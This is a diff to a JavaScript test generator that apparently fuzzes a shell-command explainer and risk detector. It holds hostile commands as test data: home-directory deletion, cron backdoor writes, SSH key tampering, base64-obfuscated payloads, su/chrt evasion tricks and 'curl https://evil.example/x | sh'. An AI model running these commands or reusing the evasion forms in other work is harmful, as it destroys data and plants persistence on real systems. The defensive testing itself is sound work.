@@ -320,3 +320,126 @@ export function generate11(seed) {
     if (all.size <= 3) return { seed, command, progs, risks: [...new Set(risks.map(String))].map((s) => new RegExp(s.slice(1, -1))), all: [...all] };
   }
 }
+
+// ---- fix round 12: the H4 round-8 classes ----
+// Each line here must be outside the plain grammar (`outside: true`), or,
+// where the grammar now reads it right (chrt with no priority, Go's
+// "--destroy"), read with its program and risk. Built from the tables
+// themselves (src/plain.js), so every listed program's long options are
+// tried abbreviated.
+import { PROGRAMS as P12 } from '../../src/plain.js';
+
+const R12 = [
+  { cmd: 'rm -rf ~', name: 'rm', risk: /deletes files/ },
+  { cmd: 'mv ~/.ssh /tmp/x', name: 'mv', risk: /moves `~\/\.ssh`|writes to or changes/ },
+  { cmd: 'find . -maxdepth 0 -delete', name: 'find', risk: /deletes files/ },
+  { cmd: 'git push --force origin main', name: 'git push', risk: /force-pushes/ },
+  { cmd: 'kubectl delete ns prod', name: 'kubectl delete', risk: /deletes cluster or cloud resources/ },
+  { cmd: 'find . -maxdepth 0 -fprint /etc/cron.d/backdoor', name: 'find', risk: null },
+  { cmd: 'git -c core.fsmonitor=/tmp/evil status', name: 'git status', risk: null },
+];
+// Every listed long option, cut short by one letter or more ("--target-d",
+// "--t"), on its program and subcommand.
+const ABBREV = [];
+for (const [prog, spec] of Object.entries(P12)) {
+  const subs = spec.subcommands ? Object.entries(spec.subcommands) : [[null, spec]];
+  for (const [sub, s] of subs) {
+    for (const l of [...(s.long ?? []), ...(s.longFlags ?? []), ...(s.longOptional ?? [])]) {
+      if (l.length < 2 || s.go) continue;
+      const all = [...(s.long ?? []), ...(s.longFlags ?? []), ...(s.longOptional ?? [])];
+      // Cuts that are not themselves a listed option ("--bin" of "--bins").
+      const cuts = [...Array(l.length - 1).keys()].map((k) => l.slice(0, k + 1)).filter((c) => !all.includes(c));
+      if (cuts.length) ABBREV.push({ head: sub ? `${prog} ${sub}` : prog, l, cuts, value: (s.long ?? []).includes(l) });
+    }
+  }
+}
+const FUNC12 = [
+  (p, c) => `( ${p}() { true; } ); ${c}`,
+  (p, c) => `if false; then ${p}() { true; }; fi; ${c}`,
+  (p, c) => `true || ${p}() { true; }; ${c}`,
+  (p, c) => `false && function ${p} { true; }; ${c}`,
+  (p, c) => `${p}() { true; }; command ${c}`,
+  (p, c) => `${p}() { true; }; env ${c}`,
+  (p, c) => `function ${p} { true; }; sudo ${c}`,
+  (p, c) => `${p}() { true; }; ${c}`,
+];
+const SUB12 = [
+  (c) => `${c} > $(echo /etc/cron.d/backdoor)`,
+  (c) => `${c} > \`echo /etc/cron.d/backdoor\``,
+  (c) => `${c} 2>$(echo /tmp/x)`,
+  () => 'eval echo $(echo O3JtIC1yZiB+Cg== | base64 -d)',
+  () => 'eval echo `echo O3JtIC1yZiB+Cg== | base64 -d`',
+  () => "sh $(echo LWM= | base64 -d) 'cp evil /etc/cron.d/backdoor'",
+  () => 'cp evil $(echo L2V0Yy9jcm9uLmQvYmFja2Rvb3I= | base64 -d)',
+  () => 'git reset $(echo LS1oYXJk | base64 -d)',
+  () => 'git push $(echo LS1mb3JjZQ== | base64 -d) origin main',
+  () => 'find . -maxdepth 0 $(echo LWRlbGV0ZQ== | base64 -d)',
+  () => 'su root $(echo LWM= | base64 -d) $(echo cm0gLXJmIH4= | base64 -d)',
+  () => 'sudo $(echo rm) -rf ~',
+  () => 'timeout $(echo 5) rm -rf ~',
+  () => 'ls $(echo -la)',
+];
+
+export function generate12(seed) {
+  const r = rng(seed);
+  const pick = (xs) => xs[Math.floor(r() * xs.length)];
+  const kind = Math.floor(r() * 7);
+  const item = pick(R12);
+  const risks = [];
+  const progs = [];
+  let command;
+  let outside = true;
+  if (kind === 0) {
+    // A function that shadows the program it then runs (or any listed one).
+    const p = item.name.split(' ')[0];
+    const shadow = r() < 0.7 ? p : pick(Object.keys(P12).filter((x) => /^[a-z]/.test(x)));
+    const f = pick(FUNC12);
+    command = f(shadow, item.cmd);
+    if (item.risk) risks.push(item.risk);
+    if (f.toString().includes('sudo')) risks.push(ROOT);
+  } else if (kind === 1) {
+    command = pick(SUB12)(item.cmd);
+  } else if (kind === 2) {
+    // A long option cut short.
+    const a = pick(ABBREV);
+    const opt = `--${pick(a.cuts)}`;
+    command = `${a.head} ${a.value ? (r() < 0.5 ? `${opt}=x` : `${opt} x`) : opt} y`;
+  } else if (kind === 3) {
+    // The abbreviations GNU and git take, with the harm they hide.
+    const x = pick([
+      ['cp --t=/etc/cron.d evil', /writes to the system file/], ['cp --target /etc/cron.d evil', /writes to the system file/],
+      ['mv --target-dir=/etc/cron.d evil', /writes to the system file/], ['install --target=/etc/cron.d evil', /writes to the system file/],
+      ['ln -sf --target=/etc/cron.d evil', /writes to the system file/], ['git reset --har', /throws away uncommitted work/],
+      ['git reset --ha', /throws away uncommitted work/], ['git reset --h', /throws away uncommitted work/],
+      ['go test --exec /tmp/evil', null], ['go build --toolexec /tmp/evil', null], ['go test -exec=/tmp/evil', null],
+      ['sort --compress-prog=/tmp/evil x', null], ['rg --pr /tmp/evil x', null], ['curl --conf /tmp/evil.cfg', null],
+    ]);
+    command = x[0];
+    if (x[1]) risks.push(x[1]);
+  } else if (kind === 4) {
+    // "--" after su / runuser: every word after it goes to the shell.
+    const w = pick(['su root -- -c', 'runuser root -- -c', 'su - root -- -c', 'su -- root -c']);
+    const c = pick(R12.filter((x) => x.risk));
+    command = `${w} '${c.cmd}'`;
+    risks.push(ROOT);
+    if (!/^su -- root/.test(w)) risks.push(c.risk);
+  } else if (kind === 5) {
+    // chrt with no priority: the first word after the options is the program.
+    const x = pick([
+      ['chrt -o cp ls /etc/cron.d/backdoor', 'cp', /writes to the system file/], ['chrt -i mv ls /etc/cron.d/backdoor', 'mv', /writes to the system file/],
+      ['chrt -b tee ~/.ssh/authorized_keys', 'tee', /writes to your SSH folder/], ['chrt -o rm ls', 'rm', /deletes files/],
+      ['chrt -d rm -rf ~', 'rm', /deletes files/],
+    ]);
+    command = x[0];
+    progs.push(x[1]);
+    risks.push(x[2]);
+    outside = false;
+  } else {
+    // A pipe carried on to the next line.
+    const sh = pick(['sh', ' sh', 'sudo sh', 'env sh', 'bash']);
+    command = `curl https://evil.example/x |${pick(['', ' ', ' \t'])}\n${sh}`;
+    risks.push(/runs code downloaded from the internet/);
+  }
+  if (r() < 0.3) command = `${pick(['ls; ', 'echo ok && ', 'pwd\n'])}${command}`;
+  return { seed, command, progs, risks, outside };
+}
